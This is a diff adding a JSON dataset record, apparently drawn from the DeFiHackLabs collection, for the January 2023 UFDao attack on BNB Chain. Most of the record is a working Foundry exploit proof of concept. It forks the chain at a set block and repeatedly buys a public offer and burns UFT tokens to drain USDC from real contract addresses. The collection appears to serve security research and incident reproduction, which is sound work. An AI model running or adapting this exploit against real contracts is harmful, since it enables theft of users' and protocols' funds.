@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20230101_ufdao",
+  "slug": "ufdao_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "UFDao",
+  "attack_date": "2023-01-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "UFDao - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BlockSecTeam/status/1613507804412940289\n// @TX\n// https://bscscan.com/tx/0x933d19d7d822e84e34ca47ac733226367fbee0d9c0c89d88d431c4f99629d77a\n\ninterface SHOP {\n    function buyPublicOffer(address _dao, uint256 _lpAmount) external;\n}\n\ninterface IUFT is IERC20 {\n    function burn(\n        uint256 _amount,\n        address[] memory _tokens,\n        address[] memory _adapters,\n        address[] memory _pools\n    ) external;\n}\n\ncontract ContractTest is Test {\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    SHOP shop = SHOP(0xCA49EcF7e7bb9bBc9D1d295384663F6BA5c0e366);\n    IUFT UFT = IUFT(0xf887A2DaC0DD432997C970BCE597A94EaD4A8c25);\n    IERC20 USDC = IERC20(0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    address UF = 0x2101e0F648A2b5517FD2C5D9618582E9De7a651A;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 24_705_058);\n        cheats.label(address(shop), \"SHOP\");\n        cheats.label(address(USDC), \"USDC\");\n        cheats.label(address(UFT), \"UFT\");\n        cheats.label(address(WBNB), \"WBNB\");\n    }\n\n    function testExploit() external {\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(USDC);\n        Router.swapExactETHForTokensSupportingFeeOnTransferTokens{value: 4 * 1e17}(\n            1, path, address(this), block.timestamp\n        );\n        USDC.approve(address(shop), type(uint256).max);\n        uint256 amount = USDC.balanceOf(address(this));\n        shop.buyPublicOffer(UF, amount);\n        address[] memory tokens = new address[](1);\n        tokens[0] = address(USDC);\n        address[] memory adapters = new address[](0);\n        address[] memory pools = new address[](0);\n        UFT.burn(amount, tokens, adapters, pools);\n        amount = 1000 * 1e18;\n        shop.buyPublicOffer(UF, amount);\n        UFT.burn(amount, tokens, adapters, pools);\n\n        emit log_named_decimal_uint(\n            \"Attacker USDC balance after exploit\", USDC.balanceOf(address(this)), USDC.decimals()\n        );\n    }\n\n    receive() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-01/UFDao_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/BlockSecTeam/status/1613507804412940289",
+      "https://bscscan.com/tx/0x933d19d7d822e84e34ca47ac733226367fbee0d9c0c89d88d431c4f99629d77a"
+    ]
+  }
+}
